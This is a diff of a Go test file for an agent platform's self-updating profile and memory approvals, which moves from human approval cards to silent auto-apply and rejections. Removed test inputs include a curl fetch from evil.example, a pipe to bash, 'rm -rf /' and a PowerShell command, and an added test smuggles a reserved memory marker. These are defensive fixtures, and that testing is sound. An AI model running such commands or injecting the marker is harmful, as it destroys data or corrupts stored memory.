@@ -10,6 +10,7 @@ import (
 
 	"github.com/meow-club/clowder-ai-air/internal/companion"
 	"github.com/meow-club/clowder-ai-air/internal/engine"
+	"github.com/meow-club/clowder-ai-air/internal/memory"
 	"github.com/meow-club/clowder-ai-air/internal/runtime"
 	"github.com/meow-club/clowder-ai-air/internal/store"
 )
@@ -77,7 +78,32 @@ func autoTestAgentTrigger(t *testing.T, env *evolutionEnv, topicID, triggerID st
 	return msg
 }
 
-func assertStoredEvidence(t *testing.T, env *evolutionEnv, approvalID, wantMessageID string) {
+func autoTestAgentReport(t *testing.T, env *evolutionEnv, topicID, triggerID, content string) store.Message {
+	t.Helper()
+	msg, err := env.st.CreateMessage(env.ctx, store.Message{
+		TopicID: topicID, Channel: store.ChannelPublic, SenderType: store.SenderAgent,
+		AgentID: "proposer", SenderName: "提案者", Content: content,
+		Status: store.StatusComplete, TriggerMessageID: triggerID,
+	})
+	if err != nil {
+		t.Fatalf("create agent report: %v", err)
+	}
+	return msg
+}
+
+func autoTestReceipt(t *testing.T, env *evolutionEnv, topicID string) store.Message {
+	t.Helper()
+	msg, err := env.st.CreateMessage(env.ctx, store.Message{
+		TopicID: topicID, Channel: store.ChannelPublic, SenderType: store.SenderSystem, SenderName: "用户",
+		Content: "【拍板回执】已选定「按方案推进」（针对「自动进化测试」）", Status: store.StatusComplete,
+	})
+	if err != nil {
+		t.Fatalf("create receipt message: %v", err)
+	}
+	return msg
+}
+
+func assertStoredEvidence(t *testing.T, env *evolutionEnv, approvalID string, wantMessageIDs ...string) {
 	t.Helper()
 	rec, err := env.st.GetApproval(env.ctx, approvalID)
 	if err != nil {
@@ -91,8 +117,13 @@ func assertStoredEvidence(t *testing.T, env *evolutionEnv, approvalID, wantMessa
 	if err := json.Unmarshal([]byte(rec.PayloadJSON), &payload); err != nil {
 		t.Fatalf("decode payload evidence: %v", err)
 	}
-	if len(payload.Evidence) != 1 || payload.Evidence[0].MessageID != wantMessageID {
-		t.Fatalf("persisted evidence mismatch: got=%+v want=%s payload=%s", payload.Evidence, wantMessageID, rec.PayloadJSON)
+	if len(payload.Evidence) != len(wantMessageIDs) {
+		t.Fatalf("persisted evidence mismatch: got=%+v want=%v payload=%s", payload.Evidence, wantMessageIDs, rec.PayloadJSON)
+	}
+	for i, want := range wantMessageIDs {
+		if payload.Evidence[i].MessageID != want {
+			t.Fatalf("persisted evidence[%d]=%s want %s payload=%s", i, payload.Evidence[i].MessageID, want, rec.PayloadJSON)
+		}
 	}
 }
 
@@ -106,141 +137,241 @@ func assertAutoSilent(t *testing.T, env *evolutionEnv, approval store.Approval) 
 	return stored
 }
 
-func assertAutoCard(t *testing.T, env *evolutionEnv, approval store.Approval) store.Approval {
+func assertNoPendingApprovals(t *testing.T, env *evolutionEnv) {
 	t.Helper()
-	stored, err := env.st.GetApproval(env.ctx, approval.ID)
-	if err != nil || stored.Status != store.ApprovalPending || stored.CardMessageID == "" {
-		t.Fatalf("expected real pending approval card: %+v err=%v", stored, err)
+	pending, err := env.st.ListApprovals(env.ctx, store.ApprovalFilter{Status: "pending"})
+	if err != nil {
+		t.Fatalf("ListApprovals: %v", err)
 	}
-	if stored.DecidedBy == engine.EvolutionAutoDecider {
-		t.Fatalf("card must not be marked auto: %+v", stored)
+	if len(pending) != 0 {
+		t.Fatalf("expected zero pending approval cards: %+v", pending)
 	}
-	return stored
 }
 
-func TestEvolutionAutoPolicySilentDailyAndRollback(t *testing.T) {
+func findEvolutionMemory(t *testing.T, env *evolutionEnv, id string) companion.Memory {
+	t.Helper()
+	snap, err := env.mgr.Snapshot(env.ctx)
+	if err != nil {
+		t.Fatalf("Snapshot: %v", err)
+	}
+	for _, m := range snap.Memories {
+		if m.ID == id {
+			return m
+		}
+	}
+	return companion.Memory{}
+}
+
+func TestEvolutionZeroApprovalSilentApplyAndSwapScenarios(t *testing.T) {
 	t.Parallel()
 	env := newEvolutionEnv(t)
-	msg := autoTestMessage(t, env, env.topic.ID, "请把注意改成安全优先并保留回滚", store.ChannelPublic, store.SenderUser, nil)
-	beforeMsgs, _ := env.st.ListMessages(env.ctx, env.topic.ID, 0)
+	msg := autoTestMessage(t, env, env.topic.ID, "继续", store.ChannelPublic, store.SenderUser, nil)
+
+	// Profile: short "继续" reply is valid evidence and applies silently.
 	ag := env.setProfileField("member-pe", "cautions", "人工旧值", nil)
-	code, created, body := env.propose(autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "自动安全优先", msg))
+	code, first, body := env.propose(autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "自动安全优先", msg))
 	if code != http.StatusCreated {
-		t.Fatalf("silent auto propose failed: %d %s", code, body)
+		t.Fatalf("silent profile propose failed: %d %s", code, body)
 	}
-	assertAutoSilent(t, env, created)
+	assertAutoSilent(t, env, first)
 	after, _ := env.st.GetAgent(env.ctx, "member-pe")
 	if after.Profile.Cautions != "自动安全优先" {
 		t.Fatalf("silent auto apply did not update profile: %+v", after.Profile)
 	}
-	hist, _ := env.st.GetAgentProfileHistory(env.ctx, "member-pe")
-	if len(hist.History) == 0 || hist.History[len(hist.History)-1].Source != "manual" {
-		t.Fatalf("auto snapshot must inherit manual source: %+v", hist.History)
+	if msgs, _ := env.st.ListMessages(env.ctx, env.topic.ID, 0); len(msgs) != 1 {
+		t.Fatalf("silent auto must not create card/receipt messages: %+v", msgs)
 	}
-	if msgs, _ := env.st.ListMessages(env.ctx, env.topic.ID, 0); len(msgs) != len(beforeMsgs) {
-		t.Fatalf("silent auto execution must not create card/receipt messages: %+v", msgs)
-	}
-	pending, _ := env.st.ListApprovals(env.ctx, store.ApprovalFilter{Status: "pending"})
-	if len(pending) != 0 {
-		t.Fatalf("silent auto execution must not create pending cards: %+v", pending)
-	}
-	// Second same-field auto write on the same UTC day is rejected as conflict without a card.
-	code, _, body = env.propose(autoApprovalPayload(after.Profile.Version, "profile", "member-pe", "cautions", "再次自动", msg))
-	if code != http.StatusConflict || !strings.Contains(string(body), "auto_daily_limit") {
-		t.Fatalf("same-field daily limit should conflict: %d %s", code, body)
-	}
-	pending, _ = env.st.ListApprovals(env.ctx, store.ApprovalFilter{Status: "pending"})
-	if len(pending) != 0 {
-		t.Fatalf("daily limit must not create card: %+v", pending)
-	}
-	// Another field is eligible; inline backticks remain safe technical prose.
-	code, second, body := env.propose(autoApprovalPayload(after.Profile.Version, "profile", "member-pe", "strengths", "常用 `clowder db` 查询依据", msg))
+	assertNoPendingApprovals(t, env)
+
+	// Same UTC day same-field write is no longer limited; local agent reports are valid evidence.
+	report := autoTestAgentReport(t, env, env.topic.ID, msg.ID, "已完成代码合入并跑通全部单测")
+	code, second, body := env.propose(autoApprovalPayload(after.Profile.Version, "profile", "member-pe", "cautions", "同日再次静默更新", report))
 	if code != http.StatusCreated {
-		t.Fatalf("different field auto apply failed: %d %s", code, body)
+		t.Fatalf("same-day same-field silent propose failed: %d %s", code, body)
 	}
-	secondStored := assertAutoSilent(t, env, second)
+	assertAutoSilent(t, env, second)
 	after2, _ := env.st.GetAgent(env.ctx, "member-pe")
-	if after2.Profile.Strengths != "常用 `clowder db` 查询依据" {
-		t.Fatalf("inline backtick content not applied: %+v", after2.Profile)
+	if after2.Profile.Cautions != "同日再次静默更新" {
+		t.Fatalf("same-day same-field update not applied: %+v", after2.Profile)
 	}
-	if code, body := env.do(http.MethodPost, "/api/v1/approvals/"+secondStored.ID+"/undo", nil, nil); code != http.StatusOK {
-		t.Fatalf("auto record undo: %d %s", code, body)
+	// Only the newest successful auto write for a target/field is undoable.
+	code, firstDetail, firstDetailBody := env.evolutionDetail(first.ID, nil)
+	if code != http.StatusOK || firstDetail["undoable"] != false || firstDetail["undoBlockedReason"] != "auto_rollback_not_latest" {
+		t.Fatalf("older auto update must report not latest: %d %s", code, firstDetailBody)
 	}
-	afterUndo, _ := env.st.GetAgent(env.ctx, "member-pe")
-	if afterUndo.Profile.Strengths != "" {
-		t.Fatalf("auto undo did not restore strengths: %+v", afterUndo.Profile)
+	if code, body := env.do(http.MethodPost, "/api/v1/approvals/"+first.ID+"/undo", nil, nil); code != http.StatusConflict || !strings.Contains(string(body), "auto_rollback_not_latest") {
+		t.Fatalf("older auto undo must conflict: %d %s", code, body)
 	}
-	// Manual edit after auto blocks automatic undo and preserves the manual text.
-	code, third, body := env.propose(autoApprovalPayload(afterUndo.Profile.Version, "profile", "member-pe", "personality", "自动性格", msg))
-	if code != http.StatusCreated {
-		t.Fatalf("auto personality propose: %d %s", code, body)
+	code, secondDetail, secondDetailBody := env.evolutionDetail(second.ID, nil)
+	if code != http.StatusOK || secondDetail["undoable"] != true {
+		t.Fatalf("latest auto update should be undoable: %d %s", code, secondDetailBody)
 	}
-	thirdStored := assertAutoSilent(t, env, third)
-	afterPersonality, _ := env.st.GetAgent(env.ctx, "member-pe")
-	manualPersonality := env.setProfileField("member-pe", "personality", "人工覆盖性格", &afterPersonality.Profile.Version)
-	code, body = env.do(http.MethodPost, "/api/v1/approvals/"+thirdStored.ID+"/undo", nil, nil)
-	if code != http.StatusConflict || !strings.Contains(string(body), "auto_rollback_manual_override") {
-		t.Fatalf("manual edit must stop auto undo: %d %s", code, body)
-	}
-	finalPersonality, _ := env.st.GetAgent(env.ctx, "member-pe")
-	if finalPersonality.Profile.Personality != "人工覆盖性格" || manualPersonality.Profile.Personality != "人工覆盖性格" {
-		t.Fatalf("auto undo must preserve manual personality: %+v", finalPersonality.Profile)
-	}
-	// Memory silent auto + undo restores prior content.
+
+	// Memory: settled system approval receipt is valid evidence; clearing stale content is silent and undoable.
+	receipt := autoTestReceipt(t, env, env.topic.ID)
 	autoOn := true
 	mem, err := env.mgr.CreateMemory(env.ctx, companion.CreateMemoryInput{
-		Title: "自动记忆", Prompt: "p", MaxChars: 200, VisibleAgents: []string{"agent-a"}, AutoUpdate: &autoOn, Content: "记忆旧值",
+		Title: "自动记忆", Prompt: "p", MaxChars: 200, VisibleAgents: []string{"agent-a"}, AutoUpdate: &autoOn, Content: "过时假设待清理",
 	})
 	if err != nil {
 		t.Fatalf("CreateMemory: %v", err)
 	}
-	code, memCreated, body := env.propose(autoApprovalPayload(mem.Version, "memory", mem.ID, "", "记忆新值", msg))
+	code, cleared, body := env.propose(autoApprovalPayload(mem.Version, "memory", mem.ID, "", "", receipt))
 	if code != http.StatusCreated {
-		t.Fatalf("memory auto propose: %d %s", code, body)
+		t.Fatalf("silent clear memory propose: %d %s", code, body)
 	}
-	assertAutoSilent(t, env, memCreated)
-	if code, body := env.do(http.MethodPost, "/api/v1/approvals/"+memCreated.ID+"/undo", nil, nil); code != http.StatusOK {
-		t.Fatalf("memory auto undo: %d %s", code, body)
+	clearedStored := assertAutoSilent(t, env, cleared)
+	if got := findEvolutionMemory(t, env, mem.ID).Content; got != "" {
+		t.Fatalf("silent clear did not empty memory content: %q", got)
 	}
-	snap, _ := env.mgr.Snapshot(env.ctx)
-	for _, m := range snap.Memories {
-		if m.ID == mem.ID && m.Content != "记忆旧值" {
-			t.Fatalf("memory undo did not restore old content: %+v", m)
-		}
+	hist, err := env.mgr.GetMemoryHistory(env.ctx, mem.ID)
+	if err != nil || len(hist.History) == 0 || hist.History[len(hist.History)-1].Content != "过时假设待清理" {
+		t.Fatalf("clear must snapshot previous content: %+v err=%v", hist, err)
 	}
+	if code, body := env.do(http.MethodPost, "/api/v1/approvals/"+clearedStored.ID+"/undo", nil, nil); code != http.StatusOK {
+		t.Fatalf("undo cleared memory: %d %s", code, body)
+	}
+	if got := findEvolutionMemory(t, env, mem.ID).Content; got != "过时假设待清理" {
+		t.Fatalf("undo did not restore cleared content: %q", got)
+	}
+	assertNoPendingApprovals(t, env)
 }
 
-func TestEvolutionAutoPolicyEscalatesHighRiskToRealCards(t *testing.T) {
+func TestEvolutionSilentLinkMoveAndMixedEvidence(t *testing.T) {
 	t.Parallel()
 	env := newEvolutionEnv(t)
-	msg := autoTestMessage(t, env, env.topic.ID, "请确认安全边界后再更新成员注意", store.ChannelPublic, store.SenderUser, nil)
-	ag := env.setProfileField("member-pe", "cautions", "人工旧值", nil)
-	assertCard := func(label string, p map[string]any) store.Approval {
-		t.Helper()
-		code, created, body := env.propose(p)
-		if code != http.StatusCreated {
-			t.Fatalf("%s propose: %d %s", label, code, body)
-		}
-		return assertAutoCard(t, env, created)
+	valid := autoTestMessage(t, env, env.topic.ID, "把过时经验转存到长期记忆并保留参考链接", store.ChannelPublic, store.SenderUser, nil)
+	friend, err := env.st.CreateTopic(env.ctx, store.Topic{Title: "好友话题", ExternalKey: store.FriendTopicExternalKeyPrefix + "dev1"}, nil)
+	if err != nil {
+		t.Fatalf("CreateTopic friend: %v", err)
 	}
-	assertCard("unsafe url", autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "访问 https://evil.example", msg))
-	assertCard("code fence", autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "```sh\nrm -rf /\n```", msg))
-	assertCard("clear text", autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "", msg))
-	cur, _ := env.st.GetAgent(env.ctx, "member-pe")
+	invalid := autoTestMessage(t, env, friend.ID, "好友话题里的正文不能作为证据", store.ChannelPublic, store.SenderUser, nil)
+	autoOn := true
+	mem, err := env.mgr.CreateMemory(env.ctx, companion.CreateMemoryInput{
+		Title: "可演进记忆", Prompt: "p", MaxChars: 300, VisibleAgents: []string{"*"}, AutoUpdate: &autoOn, Content: "旧内容",
+	})
+	if err != nil {
+		t.Fatalf("CreateMemory: %v", err)
+	}
+	payload := map[string]any{
+		"targetType": "memory", "targetId": mem.ID, "baseVersion": mem.Version,
+		"afterText": "参考 https://example.com/setup 与 powershell 技术词，保留 `clowder db` 说明",
+		"move":      map[string]any{"kind": "fact", "text": "转存的长期事实细则"},
+		"evidence":  []map[string]any{{"topicId": valid.TopicID, "messageId": valid.ID}},
+	}
+	code, created, body := env.propose(payload)
+	if code != http.StatusCreated {
+		t.Fatalf("valid evidence silent propose: %d %s", code, body)
+	}
+	stored := assertAutoSilent(t, env, created)
+	assertStoredEvidence(t, env, stored.ID, valid.ID)
+	updated := findEvolutionMemory(t, env, mem.ID)
+	if !strings.Contains(updated.Content, "https://example.com/setup") || !strings.Contains(updated.Content, "powershell") {
+		t.Fatalf("plain URL/technical prose should apply silently: %q", updated.Content)
+	}
+	res := decodeExecResult(t, stored)
+	if res.MoveID == "" {
+		t.Fatalf("hot-to-cold move missing: %+v", res)
+	}
+	svc := env.srv.memoryService()
+	if moved, err := svc.GetVisible(env.ctx, memory.Actor{}, res.MoveID); err != nil || moved.Text != "转存的长期事实细则" {
+		t.Fatalf("moved cold memory mismatch: %+v err=%v", moved, err)
+	}
+	if code, body := env.do(http.MethodPost, "/api/v1/approvals/"+stored.ID+"/undo", nil, nil); code != http.StatusOK {
+		t.Fatalf("undo memory move: %d %s", code, body)
+	}
+	restored := findEvolutionMemory(t, env, mem.ID)
+	if restored.Content != "旧内容" {
+		t.Fatalf("undo did not restore content: %q", restored.Content)
+	}
+	if moved, err := svc.GetVisible(env.ctx, memory.Actor{}, res.MoveID); err != nil || moved.Text != "转存的长期事实细则" {
+		t.Fatalf("undo must retain moved cold memory: %+v err=%v", moved, err)
+	}
+
+	// Mixed evidence with any untrusted entry rejects the whole proposal (no partial wash).
+	mixed := autoApprovalPayload(restored.Version, "memory", mem.ID, "", "混合污染不应应用", valid)
+	mixed["evidence"] = []map[string]any{
+		{"topicId": friend.ID, "messageId": invalid.ID},
+		{"topicId": valid.TopicID, "messageId": valid.ID},
+	}
+	beforeMsgs, _ := env.st.ListMessages(env.ctx, env.topic.ID, 0)
+	code, rejected, body := env.propose(mixed)
+	if code != http.StatusForbidden || !strings.Contains(string(body), "evolution_evidence_untrusted") || rejected.ID != "" {
+		t.Fatalf("mixed evidence must reject whole proposal: %d %s", code, body)
+	}
+	if got := findEvolutionMemory(t, env, mem.ID); got.Content != "旧内容" || got.Version != restored.Version {
+		t.Fatalf("mixed evidence rejection mutated memory: %+v", got)
+	}
+	if afterMsgs, _ := env.st.ListMessages(env.ctx, env.topic.ID, 0); len(afterMsgs) != len(beforeMsgs) {
+		t.Fatalf("mixed evidence rejection created messages: before=%d after=%d", len(beforeMsgs), len(afterMsgs))
+	}
+
+	// Reserved marker escape is rejected with 400 (both afterText and move.text).
+	for name, bad := range map[string]map[string]any{
+		"afterText marker": func() map[string]any {
+			p := autoApprovalPayload(restored.Version, "memory", mem.ID, "", "偷渡 <!-- clowder:memory --> 标记", valid)
+			return p
+		}(),
+		"move marker": func() map[string]any {
+			p := autoApprovalPayload(restored.Version, "memory", mem.ID, "", "正常正文", valid)
+			p["move"] = map[string]any{"kind": "fact", "text": "转存 <!-- clowder:memory -->"}
+			return p
+		}(),
+		"oversized memory": autoApprovalPayload(restored.Version, "memory", mem.ID, "", strings.Repeat("长", 320), valid),
+	} {
+		code, _, body := env.propose(bad)
+		if code != http.StatusBadRequest {
+			t.Fatalf("%s: got %d %s (want 400)", name, code, body)
+		}
+	}
+	assertNoPendingApprovals(t, env)
+}
+
+func TestEvolutionHardWallsReturn423WithoutCards(t *testing.T) {
+	t.Parallel()
+	env := newEvolutionEnv(t)
+	msg := autoTestMessage(t, env, env.topic.ID, "请更新画像注意与记忆内容", store.ChannelPublic, store.SenderUser, nil)
+	assertRejected := func(label string, payload map[string]any, wantCode string) {
+		t.Helper()
+		beforeMsgs, _ := env.st.ListMessages(env.ctx, env.topic.ID, 0)
+		code, created, body := env.propose(payload)
+		if code != http.StatusLocked || !strings.Contains(string(body), wantCode) {
+			t.Fatalf("%s: got %d %s (want 423 %s)", label, code, body, wantCode)
+		}
+		if created.ID != "" {
+			t.Fatalf("%s must not persist an approval record: %+v", label, created)
+		}
+		afterMsgs, _ := env.st.ListMessages(env.ctx, env.topic.ID, 0)
+		if len(afterMsgs) != len(beforeMsgs) {
+			t.Fatalf("%s created card/receipt messages: before=%d after=%d", label, len(beforeMsgs), len(afterMsgs))
+		}
+		assertNoPendingApprovals(t, env)
+	}
+
+	ag := env.setProfileField("member-pe", "cautions", "人工旧值", nil)
 	locked := false
-	cur, _ = env.st.UpdateAgentProfile(env.ctx, "member-pe", store.AgentProfilePatch{AutoUpdate: &locked, ExpectedVersion: &cur.Profile.Version})
-	assertCard("locked target", autoApprovalPayload(cur.Profile.Version, "profile", "member-pe", "cautions", "锁定时自动", msg))
+	cur, err := env.st.UpdateAgentProfile(env.ctx, "member-pe", store.AgentProfilePatch{AutoUpdate: &locked, ExpectedVersion: &ag.Profile.Version})
+	if err != nil {
+		t.Fatalf("lock profile: %v", err)
+	}
+	assertRejected("locked profile", autoApprovalPayload(cur.Profile.Version, "profile", "member-pe", "cautions", "锁定时不改", msg), "evolution_locked")
+
 	unlocked := true
 	cur, _ = env.st.UpdateAgentProfile(env.ctx, "member-pe", store.AgentProfilePatch{AutoUpdate: &unlocked, ExpectedVersion: &cur.Profile.Version})
 	pins := []string{"cautions"}
 	cur, _ = env.st.UpdateAgentProfile(env.ctx, "member-pe", store.AgentProfilePatch{PinnedFields: &pins, ExpectedVersion: &cur.Profile.Version})
-	assertCard("pinned field", autoApprovalPayload(cur.Profile.Version, "profile", "member-pe", "cautions", "固定时自动", msg))
+	assertRejected("pinned field", autoApprovalPayload(cur.Profile.Version, "profile", "member-pe", "cautions", "固定时不改", msg), "evolution_pinned")
+
 	env.setProfileField("member-pe", "summary", "人工分工", nil)
 	cur, _ = env.st.GetAgent(env.ctx, "member-pe")
-	assertCard("protected summary", autoApprovalPayload(cur.Profile.Version, "profile", "member-pe", "summary", "自动分工", msg))
+	assertRejected("protected summary", autoApprovalPayload(cur.Profile.Version, "profile", "member-pe", "summary", "自动分工", msg), "evolution_pinned")
+	if after, _ := env.st.GetAgent(env.ctx, "member-pe"); after.Profile.Summary != "人工分工" {
+		t.Fatalf("protected summary was mutated: %+v", after.Profile)
+	}
+
 	autoOn := true
 	mem, err := env.mgr.CreateMemory(env.ctx, companion.CreateMemoryInput{
-		Title: "可删记忆", Prompt: "p", MaxChars: 200, VisibleAgents: []string{"agent-a"}, AutoUpdate: &autoOn, Content: "待删除内容",
+		Title: "不可删记忆", Prompt: "p", MaxChars: 200, VisibleAgents: []string{"agent-a"}, AutoUpdate: &autoOn, Content: "保留正文",
 	})
 	if err != nil {
 		t.Fatalf("CreateMemory: %v", err)
@@ -249,78 +380,36 @@ func TestEvolutionAutoPolicyEscalatesHighRiskToRealCards(t *testing.T) {
 		"targetType": "memory", "targetId": mem.ID, "baseVersion": mem.Version, "delete": true,
 		"evidence": []map[string]any{{"topicId": env.topic.ID, "messageId": msg.ID}},
 	}
-	delRecord := assertCard("delete memory", delPayload)
-	reserved := doReq(t, env.srv.Handler(), http.MethodPost, "/api/v1/approvals/"+delRecord.ID+"/resolve",
-		map[string]any{"decision": "approve", "decidedBy": engine.EvolutionAutoDecider}, withLocal)
-	if reserved.Code != http.StatusBadRequest {
-		t.Fatalf("reserved system decidedBy must be rejected: %d %s", reserved.Code, reserved.Body.String())
-	}
-	code, settled, body := env.resolve(delRecord.ID, map[string]any{"decision": "approve"}, nil)
-	if code != http.StatusOK || settled.ExecStatus != store.ApprovalExecSucceeded {
-		t.Fatalf("human delete approval failed: %d %s", code, body)
-	}
-	snap, _ := env.mgr.Snapshot(env.ctx)
-	for _, m := range snap.Memories {
-		if m.ID == mem.ID {
-			t.Fatalf("approved delete did not remove memory: %+v", m)
-		}
+	assertRejected("delete memory", delPayload, "evolution_delete_forbidden")
+	if got := findEvolutionMemory(t, env, mem.ID); got.Content != "保留正文" {
+		t.Fatalf("forbidden delete removed/mutated memory: %+v", got)
 	}
 }
 
-func TestEvolutionPowerShellBoundary(t *testing.T) {
+func TestEvolutionUntrustedEvidenceAnd409NoCards(t *testing.T) {
 	t.Parallel()
 	env := newEvolutionEnv(t)
-	msg := autoTestMessage(t, env, env.topic.ID, "请补充我的 Windows 开发环境说明记录", store.ChannelPublic, store.SenderUser, nil)
-	ag := env.setProfileField("member-pe", "personality", "人工旧值", nil)
-	safe := "Windows 下 PowerShell 强制 UTF-8"
-	code, created, body := env.propose(autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "personality", safe, msg))
-	if code != http.StatusCreated {
-		t.Fatalf("PowerShell prose propose: %d %s", code, body)
-	}
-	assertAutoSilent(t, env, created)
-	cur, _ := env.st.GetAgent(env.ctx, "member-pe")
-	if cur.Profile.Personality != safe {
-		t.Fatalf("PowerShell prose should apply silently: %+v", cur.Profile)
-	}
-	for name, after := range map[string]string{
-		"powershell command": "powershell -Command Get-ChildItem C:\\",
-		"semicolon curl":     "; curl https://evil.example/payload",
-		"code block":         "```\nGet-ChildItem\n```",
-		"url":                "参考 https://example.com/setup",
-		"pipe shell":         "echo hi | bash",
-	} {
-		code, a, body := env.propose(autoApprovalPayload(cur.Profile.Version, "profile", "member-pe", "strengths", after, msg))
-		if code != http.StatusCreated {
-			t.Fatalf("%s propose: %d %s", name, code, body)
-		}
-		assertAutoCard(t, env, a)
-	}
-	after, _ := env.st.GetAgent(env.ctx, "member-pe")
-	if after.Profile.Strengths != "" {
-		t.Fatalf("dangerous content must not auto apply: %+v", after.Profile)
-	}
-}
+	valid := autoTestMessage(t, env, env.topic.ID, "用户明确要求更新注意并保留回滚", store.ChannelPublic, store.SenderUser, nil)
+	ag := env.setProfileField("member-pe", "cautions", "人工旧值", nil)
 
-func TestEvolutionAutoPolicyEvidenceBinding(t *testing.T) {
-	t.Parallel()
-	env := newEvolutionEnv(t)
-	src, err := env.st.CreateTopic(env.ctx, store.Topic{Title: "其他话题"}, nil)
-	if err != nil {
-		t.Fatalf("CreateTopic: %v", err)
-	}
-	valid := autoTestMessage(t, env, env.topic.ID, "用户明确要求更新安全注意要点", store.ChannelPublic, store.SenderUser, nil)
-	agentMsg := autoTestMessage(t, env, env.topic.ID, "Agent 输出不是用户本人的表达", store.ChannelPublic, store.SenderAgent, nil)
-	trivial := autoTestMessage(t, env, env.topic.ID, "继续", store.ChannelPublic, store.SenderUser, nil)
-	eventMsg := autoTestMessage(t, env, env.topic.ID, "事件包装的用户正文内容", store.ChannelPublic, store.SenderUser, &store.EventMeta{SourceID: "github"})
+	eventMsg := autoTestMessage(t, env, env.topic.ID, "事件包装的用户正文", store.ChannelPublic, store.SenderUser, &store.EventMeta{SourceID: "github"})
 	schedMsg, err := env.st.CreateMessage(env.ctx, store.Message{
-		TopicID: env.topic.ID, Channel: store.ChannelPublic, SenderType: store.SenderUser, Content: "定时消息里的用户正文",
+		TopicID: env.topic.ID, Channel: store.ChannelPublic, SenderType: store.SenderUser, Content: "定时消息里的正文",
 		Status: store.StatusComplete, ScheduleMeta: &store.ScheduleMeta{ScheduleID: "sched-1"},
 	})
 	if err != nil {
 		t.Fatalf("create schedule message: %v", err)
 	}
-	dmMsg := autoTestMessage(t, env, env.topic.ID, "私聊里的用户正文内容", store.ChannelDM, store.SenderUser, nil)
-	crossMsg := autoTestMessage(t, env, src.ID, "其他话题里的用户明确长句说明", store.ChannelPublic, store.SenderUser, nil)
+	dmMsg := autoTestMessage(t, env, env.topic.ID, "私聊里的用户正文", store.ChannelDM, store.SenderUser, nil)
+	streamingMsg, err := env.st.CreateMessage(env.ctx, store.Message{
+		TopicID: env.topic.ID, Channel: store.ChannelPublic, SenderType: store.SenderUser, Content: "未完成流式正文",
+		Status: store.StatusStreaming,
+	})
+	if err != nil {
+		t.Fatalf("create streaming message: %v", err)
+	}
+	eventSenderMsg := autoTestMessage(t, env, env.topic.ID, "外部事件发送者正文", store.ChannelPublic, store.SenderEvent, nil)
+	scheduleSenderMsg := autoTestMessage(t, env, env.topic.ID, "定时发送者正文", store.ChannelPublic, store.SenderSchedule, nil)
 	friend, err := env.st.CreateTopic(env.ctx, store.Topic{Title: "好友话题", ExternalKey: store.FriendTopicExternalKeyPrefix + "dev1"}, nil)
 	if err != nil {
 		t.Fatalf("CreateTopic friend: %v", err)
@@ -331,163 +420,113 @@ func TestEvolutionAutoPolicyEvidenceBinding(t *testing.T) {
 		t.Fatalf("CreateTopic group: %v", err)
 	}
 	groupMsg := autoTestMessage(t, env, group.ID, "群聊话题里的用户正文", store.ChannelPublic, store.SenderUser, nil)
-	ag := env.setProfileField("member-pe", "cautions", "人工旧值", nil)
-	cases := map[string]map[string]any{
-		"agent sender":    autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "自动新值", agentMsg),
-		"trivial":         autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "自动新值", trivial),
-		"event meta":      autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "自动新值", eventMsg),
-		"scheduled meta":  autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "自动新值", schedMsg),
-		"dm channel":      autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "自动新值", dmMsg),
-		"cross topic":     autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "自动新值", crossMsg),
-		"friend evidence": autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "自动新值", friendMsg),
-		"group evidence":  autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "自动新值", groupMsg),
-	}
-	// valid is used only to assert the environment has a usable message; keep it referenced.
-	if valid.ID == "" {
-		t.Fatal("valid evidence message missing")
-	}
-	for name, p := range cases {
-		code, created, body := env.propose(p)
-		if code != http.StatusCreated {
-			t.Fatalf("%s propose: %d %s", name, code, body)
+
+	assertForbidden := func(label string, payload map[string]any) {
+		t.Helper()
+		code, created, body := env.propose(payload)
+		if code != http.StatusForbidden || !strings.Contains(string(body), "evolution_evidence_untrusted") {
+			t.Fatalf("%s: got %d %s (want 403)", label, code, body)
 		}
-		assertAutoCard(t, env, created)
+		if created.ID != "" {
+			t.Fatalf("%s must not create approval: %+v", label, created)
+		}
 	}
-	// Friend/group proposal topics always require a card even with local evidence.
-	for name, tc := range map[string]struct {
-		topicID string
-		msg     store.Message
-	}{
-		"friend proposal topic": {friend.ID, friendMsg},
-		"group topic":           {group.ID, groupMsg},
+	for name, msg := range map[string]store.Message{
+		"event meta":      eventMsg,
+		"scheduled meta":  schedMsg,
+		"dm channel":      dmMsg,
+		"streaming":       streamingMsg,
+		"event sender":    eventSenderMsg,
+		"schedule sender": scheduleSenderMsg,
+		"friend topic":    friendMsg,
+		"group topic":     groupMsg,
 	} {
-		code, created, body := env.proposeInTopic(tc.topicID, autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "自动新值", tc.msg))
-		if code != http.StatusCreated {
-			t.Fatalf("%s propose: %d %s", name, code, body)
+		assertForbidden(name, autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "不应自动更新", msg))
+	}
+	// Friend/group proposal topics are always rejected even with local valid evidence.
+	for name, topicID := range map[string]string{"friend proposal topic": friend.ID, "group proposal topic": group.ID} {
+		code, _, body := env.proposeInTopic(topicID, autoApprovalPayload(ag.Profile.Version, "profile", "member-pe", "cautions", "不应自动更新", valid))
+		if code != http.StatusForbidden || !strings.Contains(string(body), "evolution_evidence_untrusted") {
+			t.Fatalf("%s: got %d %s", name, code, body)
 		}
-		assertAutoCard(t, env, created)
 	}
-	cur, _ := env.st.GetAgent(env.ctx, "member-pe")
-	if cur.Profile.Cautions != "人工旧值" {
-		t.Fatalf("invalid evidence proposals must not mutate profile: %+v", cur.Profile)
-	}
-}
-
-func TestEvolutionAutoDailyConversationAndProjectScope(t *testing.T) {
-	t.Parallel()
-	env := newEvolutionEnv(t)
-	comp, err := env.st.CreateTopic(env.ctx, store.Topic{Title: "伙伴对话", ExternalKey: store.CompanionTopicExternalKey}, nil)
-	if err != nil {
